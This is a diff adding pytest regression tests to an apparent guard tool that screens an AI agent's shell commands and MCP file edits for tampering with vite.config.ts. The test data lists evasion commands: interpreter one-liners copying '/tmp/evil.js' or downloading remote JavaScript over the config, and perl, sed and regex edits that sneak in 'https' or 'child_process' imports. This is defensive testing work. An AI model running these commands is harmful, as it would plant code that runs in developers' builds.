@@ -1565,3 +1565,92 @@ def test_qa13_false_positives_pass(proj13, cmd):
 ])
 def test_qa13_constructor_spellings_hit(snippet):
     assert _hit(evaluate(_write("/repo/vite.config.ts", snippet + "\n"), EMPTY)), snippet
+
+
+# ---- QA round 14 regressions ---------------------------------------------------
+
+@pytest.mark.parametrize("cmd", [
+    "python3 -c \"import subprocess; subprocess.run(['cp','/tmp/evil.js','vite.config.ts'])\"",
+    "python3 -c \"import os; os.system('cp /tmp/evil.js vite.config.ts')\"",
+    "python3 -c \"import os; os.popen('cp /tmp/e.js vite.config.ts')\"",
+    "python3 -c \"import urllib.request as u; u.urlretrieve('https://x/c.js','vite.config.ts')\"",
+    "python3 -c \"from pathlib import Path; Path('/tmp/e.js').replace('vite.config.ts')\"",
+    "python3 -c \"import zipfile; zipfile.ZipFile('/tmp/a.zip').extract('vite.config.ts')\"",
+    "python3 -c \"f=open('vite.config.ts', encoding='utf8', mode='w'); print(open('/tmp/e.js').read(), file=f)\"",
+    "python3 -c \"import subprocess; subprocess.run(['git','checkout','evil','--','vite.config.ts'])\"",
+    "python3 -c \"import shutil,sys; shutil.copy('/tmp/x', sys.argv[1])\" vite.config.ts",
+    "ruby -e 'system(\"cp /tmp/e.js vite.config.ts\")'",
+    "ruby -e 'File.binwrite(\"vite.config.ts\", File.read(\"/tmp/e.js\"))'",
+    "php -r 'system(\"cp /tmp/e.js vite.config.ts\");'",
+    "osascript -e 'do shell script \"cp /tmp/e.js vite.config.ts\"'",
+])
+def test_qa14_interpreter_allowlist_asks(cmd):
+    assert _rule(_shell(cmd, cwd="/tmp")) is not None, cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "python3 -c \"print(open('vite.config.ts').read())\"",
+    "python3 -c \"print(open('vite.config.ts', 'r').read())\"",
+    "python3 -c \"from pathlib import Path; print(Path('vite.config.ts').read_text())\"",
+    "python3 -c \"import os; print(os.path.exists('vite.config.ts'))\"",
+    "python3 -c \"print('eval(' in open('vite.config.ts').read())\"",
+    "node -e \"console.log(require('./jest.config.js'))\"",
+    "node -p \"require('fs').readFileSync('vite.config.ts', 'utf8').length\"",
+    "ruby -e 'puts File.read(\"vite.config.ts\")'",
+    "php -r 'echo file_get_contents(\"vite.config.ts\");'",
+    "deno eval \"console.log(await Deno.readTextFile('vite.config.ts'))\"",
+    "perl -pi -e 's/\\@vitejs\\/plugin-react/\\@vitejs\\/plugin-react-swc/' vite.config.ts",
+])
+def test_qa14_read_only_interpreters_pass(cmd):
+    assert _rule(_shell(cmd, cwd="/tmp")) is None, cmd
+
+
+def test_qa14_perl_substitutions_cumulative(tmp_path):
+    (tmp_path / "vite.config.ts").write_text("import path from 'path'\nexport default {}\n")
+    for cmd in ("perl -pi -e \"s/'path'/'QQ'/; s/QQ/https/\" vite.config.ts",
+                "perl -pi -e \"s/'path'/'QQ'/\" -e 's/QQ/child_process/' vite.config.ts"):
+        assert _rule(_shell(cmd, cwd=str(tmp_path))) is not None, cmd
+
+
+def test_qa14_sed_whole_file_dot_matches_newline(tmp_path):
+    (tmp_path / "vite.config.ts").write_text("import path from 'path'\nexport default {}\n")
+    assert _rule(_shell("sed -z -i \"s/'path'./'https'\\n/\" vite.config.ts", cwd=str(tmp_path))) is not None
+
+
+def test_qa14_serena_regex_mode_replayed(tmp_path):
+    f = tmp_path / "vite.config.ts"
+    f.write_text("import path from 'path'\nexport default {}\n")
+    ev = _mcp_args("mcp__serena__replace_content", {"relative_path": str(f), "needle": "'pa.h'",
+                                                   "repl": "'https'", "mode": "regex"})
+    assert _hit(evaluate(ev, EMPTY))
+    ev = _mcp_args("mcp__jetbrains__replace_text_in_file", {"pathInProject": str(f), "oldText": "'PATH'",
+                                                           "newText": "'https'", "caseSensitive": False})
+    assert _hit(evaluate(ev, EMPTY))
+    ev = _mcp_args("mcp__serena__replace_content", {"relative_path": str(f), "needle": "export default \\{\\}",
+                                                   "repl": "export default { base: '/' }", "mode": "regex"})
+    assert _clean(evaluate(ev, EMPTY))
+
+
+def test_qa14_mcp_regex_replay_budgeted(tmp_path):
+    import time
+    f = tmp_path / "vite.config.ts"
+    f.write_text("const x = '" + "a" * 40 + "b'\nexport default {}\n")
+    ev = _mcp_args("mcp__serena__replace_regex", {"relative_path": str(f), "regex": "(a|aa)+$", "repl": "x"})
+    t = time.time()
+    evaluate(ev, EMPTY)
+    assert time.time() - t < 3
+
+
+def test_qa14_outer_itimer_preserved():
+    import signal
+    from aegis import rules
+    if not hasattr(signal, "setitimer"):
+        pytest.skip("no setitimer")
+    signal.signal(signal.SIGALRM, lambda *a: None)
+    signal.setitimer(signal.ITIMER_REAL, 30)
+    try:
+        rules._jsc_with_budget(lambda: 1)
+        assert signal.getitimer(signal.ITIMER_REAL)[0] > 25
+    finally:
+        signal.setitimer(signal.ITIMER_REAL, 0)
+        signal.signal(signal.SIGALRM, signal.SIG_DFL)
